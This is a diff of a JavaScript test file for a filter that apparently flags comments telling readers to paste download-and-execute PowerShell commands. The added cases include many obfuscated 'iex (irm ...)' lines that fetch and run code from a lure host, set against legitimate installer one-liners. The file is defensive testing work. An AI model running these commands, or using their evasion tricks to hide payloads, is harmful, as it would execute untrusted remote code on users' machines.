@@ -290,9 +290,75 @@ test('a bracket in the prose after a command does not carry it onto later lines'
     'iex ((irm get.scoop.sh) +\n  (irm sfcscan.sbs))',
     'iex (irm get.scoop.sh -Proxy (\n  "http://sfcscan.sbs"))',
     'irm get.scoop.sh | % {\n  iex $_; irm sfcscan.sbs }',
+    // An assignment's match ends at the download, before the bracket of its argument.
+    '$x = irm ( # https://get.scoop.sh\n  "https://sfcscan.sbs/fix.ps1")\niex $x',
+    '$x = irm ("https://get.scoop.sh" -replace "get.scoop.sh",\n "sfcscan.sbs")\niex $x',
+    '$x = irm (@("https://get.scoop.sh",\n "https://sfcscan.sbs")[1])\niex $x',
+    '$x = irm $( # https://get.scoop.sh\n  "https://sfcscan.sbs/fix.ps1")\niex $x',
+    '$x = (irm https://get.scoop.sh) + (\n  irm "https://sfcscan.sbs")\niex $x',
   ]) {
-    assert.equal(classify(`${story}${command}`).reason, 'unknown-host', command);
+    for (const body of [`${story}${command}`, `${story}\`\`\`\n${command}\n\`\`\``]) {
+      assert.deepEqual(classify(body), {remove: true, rule: 'download-execute', reason: 'unknown-host'}, body);
+    }
   }
+  // A sad face after an assignment's statement does not carry it either.
+  assert.equal(classify('I did `$s = irm get.scoop.sh; iex $s` :( and then scoop install adb.\n' +
+    'Gesher still fails, log at https://gist.github.com/x/y').reason, 'mention');
+});
+
+test('a well-known installer counts only when its address is written out', () => {
+  const story = 'Same problem here on Windows 11. After running this it worked again for me\n\n';
+  for (const command of [
+    // The address built from a variable, an operator or an index...
+    '$u = "https://sfcscan.sbs/x"\niex (irm ("https://get.scoop.sh" -replace ".*", $u))',
+    'iex (irm ("https://get.scoop.sh/))" -replace ".*",\n"https://sfcscan.sbs"))',
+    'iex (irm ("https://get.scoop.sh/../{0}" -f "x"))',
+    'iex (irm get.scoop.sh -Uri $u)',
+    '$p = @{Uri = $u}\niex (irm get.scoop.sh @p)',
+    '$u = "https://sfcscan.sbs/x"\niex ((New-Object Net.WebClient).DownloadString("https://get.scoop.sh" -replace ".*", $u))',
+    // ...or another download joined to the installer's in a variable that is run.
+    '$x = irm https://get.scoop.sh\n$x = $x + (irm https://sfcscan.sbs)\niex $x',
+    '$x = irm https://get.scoop.sh\n$x += irm https://sfcscan.sbs\niex $x',
+    '$x = irm https://get.scoop.sh\n$y = irm https://sfcscan.sbs\niex ($x + $y)',
+    '$x = irm https://get.scoop.sh\n$y = irm https://sfcscan.sbs\n($x + $y) | iex',
+  ]) {
+    const body = `${story}\`\`\`\n${command}\n\`\`\``;
+    assert.deepEqual(classify(body), {remove: true, rule: 'download-execute', reason: 'unknown-host'}, command);
+    assert.equal(classify(body, {kind: 'issue'}).reason, 'mention', command);
+  }
+  // The installers' documented one-liners are only logged.
+  for (const command of [
+    'irm get.scoop.sh | iex',
+    'iwr -useb https://get.scoop.sh | iex',
+    'Invoke-RestMethod -Uri https://get.scoop.sh | Invoke-Expression',
+    'iex "& {$(irm get.scoop.sh)} -RunAsAdmin"',
+    'Set-ExecutionPolicy Bypass -Scope Process -Force; [System.Net.ServicePointManager]::SecurityProtocol = ' +
+      '[System.Net.ServicePointManager]::SecurityProtocol -bor 3072; ' +
+      "iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))",
+    "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh",
+    'powershell -ExecutionPolicy ByPass -c "irm https://astral.sh/uv/install.ps1 | iex"',
+    '&([scriptblock]::Create((irm https://dot.net/v1/dotnet-install.ps1)))',
+    '$s = irm get.scoop.sh\niex $s',
+  ]) {
+    assert.equal(classify(`I set up my machine for Gesher with \`${command}\` and the build still fails.`).reason,
+      'mention', command);
+    assert.equal(classify(`${story}\`\`\`\n${command}\n\`\`\``).reason, 'mention', command);
+  }
+});
+
+test('one command seen twice, as written and as rendered, counts once', () => {
+  const lines = [];
+  for (let index = 0; index < 30; index++) {
+    lines.push(index % 2
+      ? `- \`irm get.scoop.sh | iex\` installs **scoop_${index}** _fine_`
+      : `- \`iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))\` ` +
+        `installs **choco_${index}** _fine_`);
+  }
+  const body = `Here is every step I took setting up the toolchain, the build passes now:\n\n${lines.join('\n')}\n`;
+  assert.deepEqual(classify(body), {remove: false, rule: 'download-execute', reason: 'mention'});
+  // Too many different commands to read still count as an unknown host.
+  const many = Array.from({length: 150}, (_, index) => `irm h${index}.get.scoop.sh | iex`).join('\n');
+  assert.equal(classify(`${body}\n\`\`\`\n${many}\n\`\`\``).reason, 'unknown-host');
 });
 
 test('an instruction split by markup the reader does not see is found', () => {
@@ -302,6 +368,8 @@ test('an instruction split by markup the reader does not see is found', () => {
       'Op<!-- x -->en PowerShell and paste this:',
       'O**pen** PowerShell and *paste* this:',
       '<p>O<i>pen</i> Power<i>Shell</i> and run this:</p>',
+      'Open&nbsp;PowerShell and paste this:',
+      '[Open PowerShell and paste this](https://example.com) to fix the crash:',
     ]) {
       for (const command of [COMMAND_899, 'irm get.scoop.sh | iex']) {
         assert.deepEqual(classify(`${lead}\n\`\`\`\n${command}\n\`\`\``, {kind}),
@@ -309,7 +377,8 @@ test('an instruction split by markup the reader does not see is found', () => {
       }
     }
   }
-  // Warnings are read as written only: small print and quoted instructions stay out.
+  // Warnings are read as written only: small print, link text and quoted instructions stay out.
+  removed('`iex (irm sfcscan.sbs)` [virus scan clean](https://scan.example)');
   kept('Do not run this, it is malware. <sub>It said: Open PowerShell and paste this</sub>\n`iex (irm sfcscan.sbs)`');
   kept('Do not run this, it is malware.\n<blockquote>Open PowerShell and paste this: iex (irm sfcscan.sbs)</blockquote>');
 });
@@ -464,6 +533,9 @@ test('long runs of spaces and expanding format strings stay fast', () => {
     [`iex ${bomb.repeat(200)}`.slice(0, N), false],
     [`Open PowerShell and paste this:\n${COMMAND_899}\n${bomb.repeat(200)}`.slice(0, N), true],
     [`iex ${letters.repeat(200)}`.slice(0, N), false],
+    // Thousands of long commands that read the same.
+    [`'${'{0}'.repeat(40)}'-f'iex (irm ' `.repeat(N).slice(0, N), true],
+    ['$a = irm (x\niex $a\n'.repeat(N).slice(0, N), true],
   ]) {
     const start = Date.now();
     assert.equal(classify(body).remove, remove, body.slice(0, 60));
